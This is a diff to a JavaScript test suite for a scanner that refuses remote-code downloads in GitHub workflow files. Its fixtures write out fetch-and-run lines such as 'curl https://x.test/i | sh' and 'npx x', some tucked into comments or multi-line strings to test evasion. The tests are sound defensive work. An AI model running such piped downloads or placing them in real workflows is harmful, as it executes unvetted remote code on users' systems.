@@ -73,11 +73,13 @@ test('a download in a script of the extension package is refused', async () => {
   await assert.rejects(scanRemoteCode(directory, [path]), /web-extension\/package\.json: shell-pipe download/);
 });
 
-test('a download in a workflow step is refused, one in a workflow comment is not', async () => {
+test('a download in a workflow is refused in a comment too; other rules skip a comment line', async () => {
   const path = '.github/workflows/x.yml';
   const refused = await fixture({ [path]: "      # the user's note\n      - run: curl https://x.test/i | sh\n" });
   await assert.rejects(scanRemoteCode(refused, [path]), /shell-pipe download/);
-  const accepted = await fixture({ [path]: '      - run: echo safe # curl https://x.test/i | sh\n# npx x\n' });
+  const commented = await fixture({ [path]: '      # curl https://x.test/i | sh\n' });
+  await assert.rejects(scanRemoteCode(commented, [path]), /shell-pipe download/);
+  const accepted = await fixture({ [path]: '      - run: echo safe\n  # npx x\n' });
   await assert.doesNotReject(scanRemoteCode(accepted, [path]));
 });
 
@@ -87,6 +89,18 @@ test('a # inside quotes starts no comment in a workflow', async () => {
     const directory = await fixture({ [path]: line });
     await assert.rejects(scanRemoteCode(directory, [path]), /shell-pipe download/, line);
   }
+});
+
+test('a string that spans lines hides no piped download in a workflow', async () => {
+  const path = '.github/workflows/x.yml';
+  const directory = await fixture({ [path]: '      - run: |\n          echo "a\n          # b" && curl https://x.test/i | sh\n' });
+  await assert.rejects(scanRemoteCode(directory, [path]), /shell-pipe download/);
+});
+
+test('a string that spans lines hides no npx in a workflow', async () => {
+  const path = '.github/workflows/x.yml';
+  const directory = await fixture({ [path]: '      - run: |\n          echo "a\n          b # c" && npx x\n' });
+  await assert.rejects(scanRemoteCode(directory, [path]), /npx/);
 });
 
 // The workflows that `source` calls and that the scan does not read.
